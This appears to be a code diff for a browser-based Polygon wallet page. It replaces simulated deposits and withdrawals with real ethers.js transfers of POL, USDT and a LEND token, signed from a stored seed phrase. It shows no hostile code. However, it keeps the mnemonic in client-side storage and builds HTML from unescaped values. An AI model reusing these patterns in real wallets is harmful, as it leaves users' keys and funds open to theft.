+      document.getElementById("usdtUsdText").textContent = "$" + usdtUsd.toLocaleString(undefined, { minimumFractionDigits: 2, maximumFractionDigits: 2 });
+
+      document.getElementById("lendAmountText").textContent = b.lend.toLocaleString(undefined, { maximumFractionDigits: 4 });
+      document.getElementById("lendUsdText").textContent = "$" + lendUsd.toLocaleString(undefined, { minimumFractionDigits: 2, maximumFractionDigits: 2 });
+      document.getElementById("lendSubText").textContent = CONFIG.lendContract ? "LEND · Polygon" : "LEND · Contract not set";
+
+      document.getElementById("activityList").innerHTML = (stored.activity || []).map(function (item) {
         return '<div class="info-row"><span class="info-key">' + item.label +
           '</span><span style="color: var(--accent);">' + item.value + '</span></div>';
       }).join("");
     }
 
-    function openTxModal(mode) {
-      txMode = mode;
-      document.getElementById("txAmount").value = "";
-      document.getElementById("txTarget").value = "";
-      document.getElementById("txMsg").textContent = "";
-
-      if (mode === "deposit") {
-        document.getElementById("txModalTitle").textContent = "Deposit to Polygon Wallet";
-        document.getElementById("txTargetWrap").style.display = "none";
-        document.getElementById("txSubmitBtn").textContent = "Confirm Deposit";
-      } else {
-        document.getElementById("txModalTitle").textContent = "Withdraw from Polygon Wallet";
-        document.getElementById("txTargetWrap").style.display = "block";
-        document.getElementById("txSubmitBtn").textContent = "Confirm Withdraw";
-      }
-      document.getElementById("txModal").classList.add("open");
+    function openDepositModal() {
+      document.getElementById("depositModal").classList.add("open");
     }
 
-    function submitTx() {
-      const asset = document.getElementById("txAsset").value;
-      const amount = parseFloat(document.getElementById("txAmount").value);
-      const target = (document.getElementById("txTarget").value || "").trim();
-      const msg = document.getElementById("txMsg");
+    function openSendModal() {
+      document.getElementById("sendMsg").textContent = "";
+      document.getElementById("sendMsg").classList.remove("err");
+      document.getElementById("sendModal").classList.add("open");
+    }
 
-      if (!Number.isFinite(amount) || amount <= 0) {
+    async function sendOnChain() {
+      const asset = document.getElementById("sendAsset").value;
+      const to = (document.getElementById("sendTo").value || "").trim();
+      const amountStr = (document.getElementById("sendAmount").value || "").trim();
+      const msg = document.getElementById("sendMsg");
+      const btn = document.getElementById("sendSubmitBtn");
+
+      msg.classList.remove("err");
+      if (!ethers.isAddress(to)) {
+        msg.classList.add("err");
+        msg.textContent = "Invalid Polygon recipient address.";
+        return;
+      }
+      if (!amountStr || Number(amountStr) <= 0) {
         msg.classList.add("err");
         msg.textContent = "Enter a valid amount greater than 0.";
         return;
       }
 
-      const keyMap = {
-        USDT: "usdtAmount",
-        LEND: "lendAmount",
-        POL: "polAmount"
-      };
-      const key = keyMap[asset] || "usdtAmount";
+      try {
+        btn.disabled = true;
+        msg.textContent = "Signing & broadcasting...";
+        const signer = ethers.Wallet.fromPhrase(stored.phrase).connect(provider);
+        let tx;
 
-      if (txMode === "deposit") {
-        wallet[key] = (Number(wallet[key]) || 0) + amount;
-        pushActivity("Deposit " + asset, "+" + amount + " " + asset);
-        saveWallet();
-        renderMain();
-        msg.classList.remove("err");
-        msg.textContent = "Deposited " + amount + " " + asset + ".";
-      } else {
-        if (!/^0x[a-fA-F0-9]{40}$/.test(target)) {
-          msg.classList.add("err");
-          msg.textContent = "Enter a valid Polygon 0x address.";
-          return;
+        if (asset === "POL") {
+          tx = await signer.sendTransaction({
+            to: to,
+            value: ethers.parseEther(amountStr)
+          });
+        } else if (asset === "USDT") {
+          const usdt = new ethers.Contract(CONFIG.usdtContract, ERC20_ABI, signer);
+          tx = await usdt.transfer(to, ethers.parseUnits(amountStr, 6));
+        } else {
+          if (!CONFIG.lendContract) {
+            throw new Error("LEND contract address is not configured.");
+          }
+          const lend = new ethers.Contract(CONFIG.lendContract, ERC20_ABI, signer);
+          const decimals = await lend.decimals();
+          tx = await lend.transfer(to, ethers.parseUnits(amountStr, decimals));
         }
-        if (amount > (Number(wallet[key]) || 0)) {
-          msg.classList.add("err");
-          msg.textContent = "Insufficient " + asset + " balance.";
-          return;
-        }
-        wallet[key] = (Number(wallet[key]) || 0) - amount;
-        pushActivity("Withdraw " + asset, "-" + amount + " " + asset);
-        saveWallet();
+
+        msg.textContent = "Sent! Hash: " + tx.hash.slice(0, 14) + "...";
+        pushActivity("Sent " + amountStr + " " + asset, tx.hash.slice(0, 10) + "...");
+        saveStored();
         renderMain();
-        msg.classList.remove("err");
-        msg.textContent = "Withdrawn " + amount + " " + asset + ".";
+        await tx.wait();
+        await refreshOnChainBalances();
+      } catch (err) {
+        msg.classList.add("err");
+        msg.textContent = err && err.shortMessage ? err.shortMessage : (err.message || "Transaction failed.");
+      } finally {
+        btn.disabled = false;
       }
     }
 
     function openSeedModal() {
-      if (!wallet || !Array.isArray(wallet.seed) || !wallet.seed.length) {
-        alert("No 12-word phrase stored for this linked wallet.");
-        return;
-      }
-      document.getElementById("savedSeedGrid").innerHTML = wallet.seed.map(function (w, i) {
+      if (!stored || !stored.phrase) return;
+      document.getElementById("savedSeedGrid").innerHTML = stored.phrase.split(" ").map(function (w, i) {
         return '<div class="seed-word"><span>' + (i + 1) + '.</span>' + w + '</div>';
       }).join("");
       document.getElementById("seedModal").classList.add("open");
@@ -1138,15 +888,13 @@
     }
 
     function copyAddress() {
-      if (!wallet) return;
+      if (!stored || !stored.address) return;
       if (navigator.clipboard && navigator.clipboard.writeText) {
-        navigator.clipboard.writeText(wallet.address).catch(function () {});
+        navigator.clipboard.writeText(stored.address).catch(function () {});
       }
       const btn = document.getElementById("copyBtn");
       btn.textContent = "Copied!";
-      setTimeout(function () {
-        btn.textContent = "Copy";
-      }, 1500);
+      setTimeout(function () { btn.textContent = "Copy"; }, 1500);
     }
 
     function openOfficialX() {
@@ -1158,9 +906,10 @@
     }
 
     renderIcons();
-    if (wallet && wallet.address) {
+    if (stored && stored.address) {
       renderMain();
       showScreen("main");
+      refreshOnChainBalances();
     } else {
       showScreen("welcome");
     }
